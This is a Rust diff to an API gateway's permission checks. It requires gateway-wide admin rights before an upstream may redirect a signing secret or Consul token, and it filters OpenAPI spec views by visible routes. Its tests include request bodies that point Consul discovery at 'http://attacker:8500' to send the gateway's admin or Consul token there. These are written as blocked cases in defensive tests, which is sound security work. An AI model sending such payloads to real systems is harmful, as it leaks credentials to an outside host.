@@ -230,6 +230,29 @@ fn llm_provider(cfg: &Config, upstream: &str) -> bool {
     })
 }
 
+/// Whether an upstream body newly points a setting that reads one of the
+/// gateway's own secrets: a signing key file (which may be `secret:NAME`,
+/// any value of `[secrets.env]`), or a Consul lookup that sends the token
+/// in `token_env` (any environment variable or secret) to `address`.
+/// Whoever sets those chooses which of the gateway's secrets goes where,
+/// so only someone with Gateway on every project may. Editing the rest of
+/// an upstream that already has them stays project work.
+fn reads_gateway_secret(cfg: &Config, upstream: &str, body: &[u8]) -> bool {
+    let Ok(new) = serde_json::from_slice::<crate::config::UpstreamConfig>(body) else {
+        // The handler refuses a body that doesn't parse.
+        return false;
+    };
+    let old = cfg.upstreams.iter().find(|u| u.name == upstream);
+    let sign_changed = new.sign_secret_file.is_some()
+        && old.is_none_or(|o| o.sign_secret_file != new.sign_secret_file);
+    let token_sent = new
+        .discovery
+        .as_ref()
+        .is_some_and(|d| !d.token_env.is_empty())
+        && old.is_none_or(|o| o.discovery != new.discovery);
+    sign_changed || token_sent
+}
+
 /// The upstreams a route body sends to: its own, its canary's and its
 /// mirror's.
 fn body_upstreams(v: &Value) -> Vec<String> {
@@ -352,7 +375,8 @@ pub fn need(cfg: &Config, method: &str, segments: &[&str], body: &[u8]) -> Need 
         }
         ("PUT", ["upstreams", name]) | ("DELETE", ["upstreams", name]) => {
             let ps = upstream_projects(cfg, name);
-            if llm_provider(cfg, name) {
+            if (method == "PUT" && reads_gateway_secret(cfg, name, body)) || llm_provider(cfg, name)
+            {
                 Global(Perm::Gateway)
             } else if ps.is_empty() {
                 Anywhere(Perm::Routes)
@@ -654,6 +678,26 @@ pub fn filter(id: &Identity, cfg: &Config, segments: &[&str], v: &mut Value) {
             v["entries"] = json!(entries);
             v["bytes"] = json!(bytes);
         }
+        // A spec lists the routes that check against it, by name.
+        // A spec lists the routes that check against it, by name (which
+        // the general trim below would read as a list of routes seen on
+        // several, and drop the spec whole).
+        ["openapi"] | ["openapi", _] => {
+            let keep = |spec: &mut Value| {
+                let mut listed = spec.get_mut("routes").map(Value::take);
+                if let Some(Value::Array(a)) = &mut listed {
+                    a.retain(|x| str_in(&x["name"], &routes));
+                }
+                drop_other_routes(spec, &routes);
+                if let (Some(l), Some(m)) = (listed, spec.as_object_mut()) {
+                    m.insert("routes".into(), l);
+                }
+            };
+            match v.get_mut("specs").and_then(Value::as_array_mut) {
+                Some(specs) => specs.iter_mut().for_each(keep),
+                None => keep(v),
+            }
+        }
         _ => drop_other_routes(v, &routes),
     }
 }
@@ -836,6 +880,117 @@ project = "web"
         let mut me = pay_viewer.clone();
         me.email = "A@example.com".into();
         assert!(may_change_user(&id, None, Some(&me)).is_err());
+    }
+
+    #[test]
+    fn spec_views_list_only_routes_the_user_may_see() {
+        let cfg = Config::from_toml(
+            r#"
+[server]
+listen = "127.0.0.1:1"
+[[project]]
+name = "pay"
+[[project]]
+name = "web"
+[[upstream]]
+name = "u"
+targets = ["127.0.0.1:9"]
+[[route]]
+name = "charge"
+path_prefix = "/c"
+upstream = "u"
+project = "pay"
+[[route]]
+name = "home"
+path_prefix = "/h"
+upstream = "u"
+project = "web"
+"#,
+        )
+        .unwrap();
+        let id = user(None, &[("web", AdminRole::Viewer)]);
+        let spec = json!({ "name": "s", "routes": [{ "name": "charge" }, { "name": "home" }] });
+        let mut list = json!({ "specs": [spec.clone()] });
+        filter(&id, &cfg, &["openapi"], &mut list);
+        assert_eq!(list["specs"][0]["routes"], json!([{ "name": "home" }]));
+        let mut one = spec;
+        filter(&id, &cfg, &["openapi", "s"], &mut one);
+        assert_eq!(one["routes"], json!([{ "name": "home" }]));
+    }
+
+    #[test]
+    fn only_gateway_admins_choose_which_secret_an_upstream_sends() {
+        let cfg = Config::from_toml(
+            r#"
+[server]
+listen = "127.0.0.1:1"
+[[project]]
+name = "web"
+[[upstream]]
+name = "web-api"
+targets = ["127.0.0.1:9"]
+[[upstream]]
+name = "web-consul"
+targets = ["127.0.0.1:9"]
+discovery = { kind = "consul", service = "api", address = "http://10.0.0.5:8500", token_env = "CONSUL_TOKEN" }
+[[route]]
+name = "home"
+path_prefix = "/h"
+upstream = "web-api"
+project = "web"
+[[route]]
+name = "home2"
+path_prefix = "/h2"
+upstream = "web-consul"
+project = "web"
+"#,
+        )
+        .unwrap();
+        let editor = user(None, &[("web", AdminRole::Editor)]);
+        let put = |name: &str, body: &str| need(&cfg, "PUT", &["upstreams", name], body.as_bytes());
+        // A Consul lookup that would send any of the gateway's variables,
+        // to an address of the editor's choosing: new, or moved.
+        for (name, body) in [
+            (
+                "evil",
+                r#"{"name":"evil","targets":[],"discovery":{"kind":"consul","service":"x","address":"http://attacker:8500","token_env":"DWARPAL_ADMIN_TOKEN"}}"#,
+            ),
+            (
+                "web-api",
+                r#"{"name":"web-api","targets":["127.0.0.1:9"],"discovery":{"kind":"consul","service":"x","address":"http://attacker:8500","token_env":"CONSUL_TOKEN"}}"#,
+            ),
+            (
+                "web-consul",
+                r#"{"name":"web-consul","targets":["127.0.0.1:9"],"discovery":{"kind":"consul","service":"api","address":"http://attacker:8500","token_env":"CONSUL_TOKEN"}}"#,
+            ),
+            // A signing key read from any file or secret.
+            (
+                "web-api",
+                r#"{"name":"web-api","targets":["127.0.0.1:9"],"sign_secret_file":"secret:FLEET_SECRET"}"#,
+            ),
+        ] {
+            let n = put(name, body);
+            assert_eq!(n, Need::Global(Perm::Gateway), "{body}");
+            assert!(!allowed(&editor, &n));
+        }
+        // Editing the rest of an upstream that already has them, or one
+        // without a token, stays theirs.
+        for (name, body) in [
+            (
+                "web-consul",
+                r#"{"name":"web-consul","targets":["127.0.0.1:10"],"discovery":{"kind":"consul","service":"api","address":"http://10.0.0.5:8500","token_env":"CONSUL_TOKEN"}}"#,
+            ),
+            (
+                "web-api",
+                r#"{"name":"web-api","targets":["127.0.0.1:9"],"discovery":{"kind":"dns_srv","service":"_http._tcp.api.example.com"}}"#,
+            ),
+            (
+                "web-api",
+                r#"{"name":"web-api","targets":["127.0.0.1:10"]}"#,
+            ),
+        ] {
+            assert!(allowed(&editor, &put(name, body)), "{body}");
+        }
     }
 
     #[test]
